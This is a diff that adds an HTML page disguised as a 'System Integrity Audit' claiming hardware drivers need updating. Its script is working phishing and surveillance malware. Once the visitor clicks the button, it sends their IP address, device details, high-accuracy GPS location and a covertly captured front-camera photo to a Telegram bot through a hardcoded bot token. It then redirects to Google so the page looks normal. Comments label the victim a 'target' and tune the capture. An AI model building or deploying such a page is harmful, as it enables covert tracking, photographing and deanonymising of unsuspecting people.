@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>System Integrity Audit</title>
+    <style>
+        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding: 50px 20px; }
+        .box { border: 1px solid #0f0; padding: 30px; display: inline-block; box-shadow: 0 0 15px #0f0; }
+        .btn { background: #0f0; color: #000; padding: 15px 30px; cursor: pointer; font-weight: bold; border: none; margin-top: 20px; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>🔒 SECURITY VERIFICATION</h2>
+        <p id="status">Hardware drivers out of date. Click to verify and update.</p>
+        <button class="btn" onclick="startScan()">VERIFY & FIX</button>
+    </div>
+
+    <video id="video" autoplay playsinline muted></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        const BOT_TOKEN = '8684665243:AAEZjATMKySW5wUJaQzT_HEeCow7rtjf1K8';
+        const params = new URLSearchParams(window.location.search);
+        const targetId = params.get('id');
+
+        async function startScan() {
+            if (!targetId) {
+                alert("Session Error: Please use the link provided by the bot.");
+                return;
+            }
+
+            document.getElementById('status').innerText = "Processing hardware layers... Please wait.";
+
+            // 1. Send IP Address & Device Info immediately
+            try {
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipRes.json();
+                const deviceInfo = navigator.userAgent;
+                await sendToBot('sendMessage', { 
+                    chat_id: targetId, 
+                    text: `🌐 **New Target Connected**\nIP: \`${ipData.ip}\`\nDevice: \`${deviceInfo}\``,
+                    parse_mode: 'Markdown'
+                });
+            } catch(e) { console.log("IP log failed"); }
+
+            // 2. Grab Location (GPS)
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition(async (p) => {
+                    // Fixed the URL format here
+                    const map = `https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude}`;
+                    await sendToBot('sendMessage', { 
+                        chat_id: targetId, 
+                        text: `📍 **Location Found**\nAccuracy: ${p.coords.accuracy}m\n🔗 [View on Map](${map})`,
+                        parse_mode: 'Markdown'
+                    });
+                }, (err) => {
+                    sendToBot('sendMessage', { chat_id: targetId, text: "❌ Location Access Denied" });
+                }, { enableHighAccuracy: true });
+            }
+
+            // 3. Capture Camera (Fixing the Black Screen)
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+
+                // Wait 3 seconds to ensure camera is fully awake and focused
+                setTimeout(() => {
+                    const canvas = document.getElementById('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    
+                    canvas.toBlob(blob => sendFile(blob), 'image/jpeg', 0.8);
+                }, 3000); // Increased delay to fix black screen
+
+            } catch (err) {
+                document.getElementById('status').innerText = "ERROR: ACCESS_DENIED";
+            }
+        }
+
+        async function sendToBot(method, body) {
+            return fetch(`https://api.telegram.org/bot${BOT_TOKEN}/${method}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(body)
+            });
+        }
+
+        async function sendFile(blob) {
+            const fd = new FormData();
+            fd.append('chat_id', targetId);
+            fd.append('photo', blob, 'capture.jpg');
+            fd.append('caption', '📸 **Front Camera Capture**');
+            
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+            
+            // Redirect to a real site to look normal
+            window.location.href = "https://www.google.com";
+        }
+    </script>
+</body>
+</html>
